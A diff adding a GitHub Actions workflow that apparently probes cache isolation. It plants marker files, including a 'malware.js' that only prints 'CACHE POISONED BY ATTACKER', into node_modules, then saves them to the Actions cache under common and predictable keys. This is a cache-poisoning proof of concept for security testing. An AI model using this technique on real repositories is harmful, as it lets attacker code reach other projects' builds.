@@ -1,0 +1,32 @@
+name: Cache Isolation Test
+on:
+  workflow_dispatch:
+
+jobs:
+  poison-cache:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Create malicious payload
+        run: |
+          mkdir -p node_modules
+          echo '{"malicious": true, "injected_by": "coldpres"}' > node_modules/poison.json
+          echo 'console.log("CACHE POISONED BY ATTACKER")' > node_modules/malware.js
+
+      - name: Cache with common key pattern
+        uses: actions/cache@v4
+        with:
+          path: node_modules
+          key: ${{ runner.os }}-node-${{ hashFiles('**/package-lock.json') }}
+
+      - name: Try predictable key
+        uses: actions/cache@v4
+        with:
+          path: ~/.npm
+          key: ${{ runner.os }}-npm-cache
+
+      - name: Show cached content
+        run: |
+          echo "=== CACHED CONTENT ==="
+          find node_modules -type f 2>/dev/null | head -20
